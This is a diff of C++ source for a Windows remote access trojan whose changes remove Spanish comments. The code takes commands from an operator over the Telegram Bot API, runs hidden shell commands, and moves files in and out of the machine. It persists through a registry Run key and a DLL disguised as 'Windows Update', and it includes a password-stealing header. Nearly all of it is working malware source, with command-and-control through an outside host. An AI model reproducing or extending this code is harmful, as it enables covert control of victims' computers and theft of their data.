@@ -1,4 +1,4 @@
-#include "rat.h"
+﻿#include "rat.h"
 #include "screenshot.h"
 #include "minijson.h"
 #include "stealpass.h"
@@ -16,13 +16,13 @@
 namespace fs = std::filesystem;
 
 namespace {
-// Poll corto (HttpGet corta a los ~25s): timeout=15 + pausa entre polls.
+
 const long long kPollTimeout = 15;
 const DWORD kPollIdleMs = 1500;
 const DWORD kFailSleepMs = 5000;
 const DWORD kHbMs = 600000;
 const size_t kMsgMax = 4000;
-const size_t kFileMax = 20 * 1024 * 1024;  // limite descarga Bot API
+const size_t kFileMax = 20 * 1024 * 1024;
 const DWORD kExecMs = 60000;
 const char* kBoundary = "----SparkBoundaryRAT1234";
 
@@ -50,8 +50,8 @@ std::string Api(const std::string& method) {
     return "https://api.telegram.org/bot" + TG_TOKEN + "/" + method;
 }
 
-// Consola Windows habla OEM (cp850/437), Telegram exige UTF-8.
-// Convierte; si falla devuelve el original.
+
+
 std::string OemToUtf8(const std::string& s) {
     if (s.empty()) return s;
     int n = MultiByteToWideChar(CP_OEMCP, 0, s.c_str(), (int)s.size(), nullptr, 0);
@@ -62,7 +62,7 @@ std::string OemToUtf8(const std::string& s) {
     return o.empty() ? s : o;
 }
 
-// Deja UTF-8 valido: secuencias rotas -> '?'. No-op si ya es valido.
+
 std::string SanitizeUtf8(const std::string& s) {
     std::string o;
     o.reserve(s.size());
@@ -95,8 +95,8 @@ bool RSender(const std::string& text) {
             Sleep(1200);
             continue;
         }
-        // Fallo (p.ej. 400 por UTF-8 invalido): reintenta con texto saneado
-        // para que el operador vea algo en vez de silencio.
+
+
         std::string clean = SanitizeUtf8(c);
         std::string body2 = "{\"chat_id\":\"" + JsonEscape(TG_CHAT) + "\",\"text\":\"" +
                             JsonEscape(clean) + "\"}";
@@ -132,7 +132,7 @@ bool RDoc(const std::vector<uint8_t>& data, const std::string& fname, const std:
     return ok;
 }
 
-// Descarga un adjunto del mensaje via getFile. Devuelve bytes + nombre.
+
 bool RFetchAttached(const std::string& fileId, size_t maxSize,
                     std::string& outBytes, std::string& outName,
                     const std::string& fallbackName, std::string& err) {
@@ -224,13 +224,13 @@ std::string RPersistInfo(bool fix) {
         if (RegQueryValueExW(h, L"Windows Update", nullptr, &t, (LPBYTE)b, &cb) == ERROR_SUCCESS &&
             (t == REG_SZ || t == REG_EXPAND_SZ)) {
             cur = WideToUtf8(std::wstring(b, cb / 2));
-            // recorta trailing NUL
+
             size_t z = cur.find((char)0);
             if (z != std::string::npos) cur.resize(z);
         }
         RegCloseKey(h);
     }
-    // compara case-insensitive con comillas esperadas
+
     std::string want = "\"" + dest + "\"";
     std::string cl = RLower(cur), wl = RLower(want);
     keyOk = (!cur.empty() && cl == wl);
@@ -240,7 +240,7 @@ std::string RPersistInfo(bool fix) {
         InstallRatPersistence();
         r += "fixed=reinstalled\n";
     }
-    // --- lado DLL (rundll32) ---
+
     std::string ddest = RatDllPersistPath();
     DWORD dat = GetFileAttributesW(Utf8ToWide(ddest).c_str());
     bool dexists = (dat != INVALID_FILE_ATTRIBUTES && !(dat & FILE_ATTRIBUTE_DIRECTORY));
@@ -295,7 +295,7 @@ bool ParseUpdates(const std::string& resp, std::vector<RUpdate>& out) {
         if (!uid || uid->t != 3) continue;
         u.id = (long long)uid->n;
         const J* m = JGet(it, "message");
-        if (!m || m->t != 6) { out.push_back(u); continue; }  // avanza offset igual
+        if (!m || m->t != 6) { out.push_back(u); continue; }
         const J* ch = JGet(*m, "chat");
         if (ch && ch->t == 6) {
             const J* cid = JGet(*ch, "id");
@@ -322,13 +322,13 @@ bool ParseUpdates(const std::string& resp, std::vector<RUpdate>& out) {
 }
 
 struct RCtx {
-    std::string user;   // original
-    std::string host;   // original
+    std::string user;
+    std::string host;
     std::string ulow;
     std::string hlow;
-    std::string curDir;  // cwd pegajoso para /shell y /execute
+    std::string curDir;
     long long offset = 0;
-    long long bootDate = 0;  // anti-replay: ignora mensajes mas viejos
+    long long bootDate = 0;
 };
 
 bool IsMine(RCtx& c, const std::string& target) {
@@ -340,8 +340,8 @@ bool IsMine(RCtx& c, const std::string& target) {
     return false;
 }
 
-// Ejecuta un binario/comando oculto capturando stdout (tope 64KB). Devuelve
-// texto de reporte. Espera hasta kExecMs; si sigue vivo lo deja corriendo.
+
+
 std::string RunHidden(const std::string& cmdline, bool* timedOut) {
     if (timedOut) *timedOut = false;
     SECURITY_ATTRIBUTES sa{};
@@ -370,7 +370,7 @@ std::string RunHidden(const std::string& cmdline, bool* timedOut) {
         return "exec error " + std::to_string((long long)GetLastError());
     }
     DWORD wr = WaitForSingleObject(pi.hProcess, kExecMs);
-    // drena lo disponible
+
     for (;;) {
         DWORD av = 0;
         if (!PeekNamedPipe(hr, nullptr, 0, nullptr, &av, nullptr) || av == 0) break;
@@ -392,22 +392,22 @@ std::string RunHidden(const std::string& cmdline, bool* timedOut) {
     }
     std::string r = "exit=" + std::to_string((long long)code);
     if (!out.empty()) {
-        out = OemToUtf8(out);  // cmd habla OEM, Telegram exige UTF-8
+        out = OemToUtf8(out);
         r += "\n" + RTrim(TruncUtf8(out, 3000));
     }
     return r;
 }
 
-// ---- cwd pegajoso: cada /shell abre un cmd nuevo, asi el cd persiste ----
+
 static bool IsCdCmd(const std::string& verb) {
     std::string t = RLower(verb);
     if (t == "cd" || t == "chdir") return true;
     if (t.rfind("cd..", 0) == 0 || t.rfind("cd\\", 0) == 0 || t.rfind("cd/", 0) == 0) return true;
-    if (t.size() == 2 && t[1] == ':' && t[0] >= 'a' && t[0] <= 'z') return true;  // "D:"
+    if (t.size() == 2 && t[1] == ':' && t[0] >= 'a' && t[0] <= 'z') return true;
     return false;
 }
-// Resuelve el argumento de cd contra base. Vacío => false (mostrar actual).
-// Verifica que el destino exista y sea directorio.
+
+
 static bool ResolveCd(const std::string& base, const std::string& arg, std::string& outAbs) {
     outAbs.clear();
     std::string a = RTrim(arg);
@@ -416,7 +416,7 @@ static bool ResolveCd(const std::string& base, const std::string& arg, std::stri
     std::string cand;
     if (a.size() >= 2 && a[1] == ':' &&
         ((a[0] >= 'A' && a[0] <= 'Z') || (a[0] >= 'a' && a[0] <= 'z'))) {
-        if (a.size() == 2) cand = a + "\\";  // "D:" -> "D:\"
+        if (a.size() == 2) cand = a + "\\";
         else cand = a;
     } else if (a[0] == '\\' || a[0] == '/') {
         std::string drive = (base.size() >= 2 && base[1] == ':') ? base.substr(0, 2) : "C:";
@@ -455,14 +455,14 @@ std::string TempDir() {    wchar_t b[MAX_PATH];
 }
 
 void HandleUpdate(RCtx& c, const RUpdate& u) {
-    if (u.chat != TG_CHAT) return;  // solo el chat del operador
+    if (u.chat != TG_CHAT) return;
     std::string text = RTrim(u.text);
     if (text.empty() || text[0] != '/') return;
-    // /cmd resto...
+
     size_t sp = text.find_first_of(" \t");
     std::string cmd = RLower(sp == std::string::npos ? text.substr(1) : text.substr(1, sp - 1));
     std::string rest = sp == std::string::npos ? "" : RTrim(text.substr(sp + 1));
-    // /cmd@botname -> recorta sufijo
+
     size_t at = cmd.find('@');
     if (at != std::string::npos) cmd = cmd.substr(0, at);
     std::string id = c.user + "@" + c.host;
@@ -487,7 +487,7 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
             "/uninstall <t>");
         return;
     }
-    // resto de comandos: /cmd target args...
+
     size_t sp2 = rest.find_first_of(" \t");
     std::string target = sp2 == std::string::npos ? rest : rest.substr(0, sp2);
     std::string args = sp2 == std::string::npos ? "" : RTrim(rest.substr(sp2 + 1));
@@ -532,10 +532,10 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
             RSender(id + ": fichero muy grande (>20MB)");
             return;
         }
-        // getFile -> file_path
+
         std::string gresp;
         std::string gurl = Api("getFile") + "?file_id=" + u.fileId;
-        // file_id va en query: caracteres [A-Za-z0-9_-], seguro sin encode
+
         if (!HttpGet(Utf8ToWide(gurl), gresp)) { RSender(id + ": getFile error"); return; }
         J gr;
         std::string fpath;
@@ -634,7 +634,7 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
                 if (!dest.empty() && dest.back() != '\\' && dest.back() != '/') dest += "\\";
                 dest += fn;
             } else {
-                // ruta completa: crea el padre
+
                 try {
                     fs::path pp(dest = darg);
                     if (pp.has_parent_path()) {
@@ -667,7 +667,7 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
             return;
         }
         if (RatIsDll()) {
-            // modo DLL: reemplaza la copia persistente .dll (no el exe)
+
             std::string dest = RatDllPersistPath();
             try {
                 fs::path pp(dest);
@@ -726,7 +726,7 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
         }
         ExitProcess(0);
     } else if (cmd == "uninstall") {
-        // quita ambas persistencias (exe + dll) y sale
+
         HKEY h = nullptr;
         if (RegOpenKeyExW(HKEY_CURRENT_USER,
                 L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0,
@@ -743,7 +743,7 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
         std::string selfA = (n && n < MAX_PATH) ? WideToUtf8(std::wstring(self, n)) : "";
         RSender("\xF0\x9F\x91\x8B " + id + " desinstalado");
         if (isDll) {
-            // la dll esta bloqueada en memoria: borrado al reiniciar
+
             if (!selfA.empty())
                 MoveFileExW(Utf8ToWide(selfA).c_str(), nullptr, MOVEFILE_DELAY_UNTIL_REBOOT);
             HMODULE hm = RatSelfModule();
@@ -771,13 +771,13 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
     }
 }
 
-}  // namespace
+}
 
 static HANDLE gMutex = nullptr;
 
 bool ClaimRatInstance() {
     HANDLE m = CreateMutexW(nullptr, TRUE, L"Global\\Microsoft_Windows_Update_Mutex");
-    if (!m) return true;  // sin mutex: sigue (best effort)
+    if (!m) return true;
     if (GetLastError() == ERROR_ALREADY_EXISTS) {
         CloseHandle(m);
         return false;
@@ -891,8 +891,8 @@ void RunRat(const std::string& user, const std::string& host) {
     c.host = host.empty() ? "host" : host;
     c.ulow = RLower(c.user);
     c.hlow = RLower(c.host);
-    // tiempo de arranque (anti-replay) via fecha del primer getUpdates que responda
-    // flush inicial: consume pendientes sin ejecutar
+
+
     c.bootDate = (long long)time(nullptr);
     {
         std::string resp;
@@ -922,7 +922,7 @@ void RunRat(const std::string& user, const std::string& host) {
         for (auto& u : ups) {
             if (u.id >= 0 && u.id + 1 > c.offset) c.offset = u.id + 1;
             if (u.id < 0) continue;
-            if (u.date > 0 && u.date < c.bootDate - 60) continue;  // replay viejo
+            if (u.date > 0 && u.date < c.bootDate - 60) continue;
             try {
                 HandleUpdate(c, u);
             } catch (...) {}
